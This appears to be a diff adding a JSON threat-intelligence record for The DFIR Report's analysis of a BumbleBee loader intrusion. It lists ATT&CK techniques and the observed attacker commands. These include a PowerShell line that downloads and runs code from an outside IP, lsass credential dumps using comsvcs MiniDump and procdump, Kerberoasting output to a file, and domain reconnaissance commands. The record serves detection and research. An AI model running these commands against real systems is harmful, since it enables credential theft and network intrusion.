@@ -1,0 +1,193 @@
+{
+ "id": "2022-08-08-dfir-report-bumblebee-roasts-its-way-to-domain-admin",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "BumbleBee Roasts Its Way to Domain Admin",
+ "url": "https://thedfirreport.com/2022/08/08/bumblebee-roasts-its-way-to-domain-admin/",
+ "published": "2022-08-08",
+ "summary": "In this intrusion from April 2022, the threat actors used BumbleBee as the initial access vector. BumbleBee is a malware loader that was first reported by Google Threat Analysis Group in March 2022. Google TAG attributes this malware to an initial access broker (IAB) dubbed EXOTIC LILY, working with the cybercrime group FIN12/WIZARD SPIDER/DEV-0193. Read […]",
+ "techniques": [
+  "T1566",
+  "T1204.002",
+  "T1059.003",
+  "T1059.001",
+  "T1055",
+  "T1070.004",
+  "T1003.001",
+  "T1558.003",
+  "T1087.002",
+  "T1482",
+  "T1570",
+  "T1021.001",
+  "T1078",
+  "T1219",
+  "T1105",
+  "T1071.001",
+  "T1569",
+  "T1021.002",
+  "T1518",
+  "T1016",
+  "T1018",
+  "T1057",
+  "T1553.005",
+  "T1036",
+  "T1218.011",
+  "T1069.002",
+  "T1047",
+  "T1110.001"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe /c start rundll32 namr.dll,IternalJob",
+   "program": "cmd.exe",
+   "section": "Initial Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C powershell.exe -nop -w hidden -c \"IEX ((new-object net.webclient).downloadstring('http://104.243.33.50:80/a'))\"",
+   "program": "cmd.exe",
+   "section": "Execution of Cobalt Strike"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\svchost.exe",
+   "section": "GetSystem"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\rundll32.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"c:\\windows\\syswow64\\windowspowershell\\v1.0\\powershell.exe\" -Version 5.1 -s -NoLogo -NoProfile",
+   "program": "powershell.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C rundll32.exe C:\\windows\\System32\\comsvcs.dll, MiniDump 968 C:\\ProgramData\\REDACTED\\lsass.dmp full",
+   "program": "cmd.exe",
+   "section": "MiniDump"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\programdata\\procdump64.exe -accepteula -ma lsass.exe C:\\ProgramData\\lsass.dmp",
+   "program": "procdump64.exe",
+   "section": "ProcDump"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:36177/'); Invoke-Kerberoast -OutputFormat HashCat | fl | Out-File -FilePath C:\\ProgramData\\REDACTED\\ps.txt -append -force -Encoding UTF8",
+   "section": "Kerberoasting"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic product get name,version",
+   "program": "wmic.exe",
+   "section": "System Information & Software Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic /node:<REDACTED> process list brief",
+   "program": "wmic.exe",
+   "truncated": true,
+   "section": "System Information & Software Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view \\\\<REDACTED>\\Files$ /all",
+   "program": "net.exe",
+   "truncated": true,
+   "section": "System Information & Software Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "tasklist /v /s <REMOTE_IP>",
+   "program": "tasklist.exe",
+   "section": "System Information & Software Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain computers\" /dom",
+   "program": "net.exe",
+   "section": "Admin Groups and Domains Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Enterprise admins\" /domain",
+   "program": "net.exe",
+   "section": "Admin Groups and Domains Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"domain admins\" /domain",
+   "program": "net.exe",
+   "section": "Admin Groups and Domains Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup administrators",
+   "program": "net.exe",
+   "section": "Admin Groups and Domains Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /dclist:",
+   "program": "nltest.exe",
+   "section": "Admin Groups and Domains Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts",
+   "program": "nltest.exe",
+   "section": "Admin Groups and Domains Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Invoke-ShareFinder -CheckShareAccess -Verbose | Tee-Object ShareFinder.txt",
+   "section": "Invoke-ShareFinder"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "Seatbelt.exe -group=all -outputfile=\"C:\\ProgramData\\seatinfo.txt\"",
+   "program": "seatbelt.exe",
+   "section": "Seatbelt"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "%windir%\\syswow64\\rundll32.exe",
+   "section": "C2 Servers"
+  }
+ ]
+}
